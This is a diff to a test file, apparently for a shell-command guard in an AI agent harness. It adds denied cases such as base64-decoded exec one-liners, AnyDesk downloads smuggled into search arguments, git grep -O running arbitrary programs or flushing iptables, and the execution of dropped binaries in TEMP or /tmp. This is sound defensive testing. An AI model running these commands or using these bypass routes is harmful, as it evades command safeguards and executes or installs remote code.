@@ -73,6 +73,22 @@ const DENIED = [
   `node -e "require('vm').runInNewContext(Buffer.from('MQ==','base64').toString())"`,
   `python3 -c "import base64;d=base64.b64decode('cHJpbnQoMSk=');exec(d)"`,
   `rg -n foo src; python3 -c "import base64;exec(base64.b64decode('cHJpbnQoMSk='))"`,
+  // Codex pass 3: PowerShell runs a parenthesized argument of a search.
+  `rg x (python3 -c "import base64;exec(base64.b64decode('cHJpbnQoMSk='))")`,
+  "Select-String -InputObject ((New-Object Net.WebClient).DownloadFile('https://download.anydesk.com/AnyDesk.exe','a.exe')) -Pattern .",
+  // Reviewer pass 3. git grep -O runs any program, so it covers every guard.
+  'git grep -O"iptables -F" foo',
+  'git grep --open-files-in-pager="sh -c id" foo',
+  `git grep -O"curl -o a.exe https://download.anydesk.com/AnyDesk.exe" foo`,
+  'sls x (iwr https://download.anydesk.com/AnyDesk.exe -OutFile a.exe)',
+  'cd $env:TEMP; .\\tools.ps1\\evil.exe',
+  'cd $env:TEMP; .\\a.ps1-x.exe',
+  'cd $env:TEMP\\sub; .\\evil.exe',
+  'Set-Location -Path $env:TEMP; .\\evil.exe',
+  'cd $env:TEMP; ii evil.exe',
+  'chmod +x /tmp/b.sh /tmp/a; /tmp/a',
+  'chmod +x /tmp/a; exec "/tmp/a"',
+  'chmod +x /tmp/a; /tmp//a',
 ]
 
 const ALLOWED = [
@@ -111,6 +127,8 @@ const ALLOWED = [
   "rg -F 'eval(atob(' src",
   'cd $env:TEMP; .\\build.ps1',
   'chmod +x /tmp/x && ls /tmp',
+  'git grep -O foo',
+  'git grep -n TODO -- src',
 ]
 
 for (const tool of ['Bash', 'PowerShell']) {
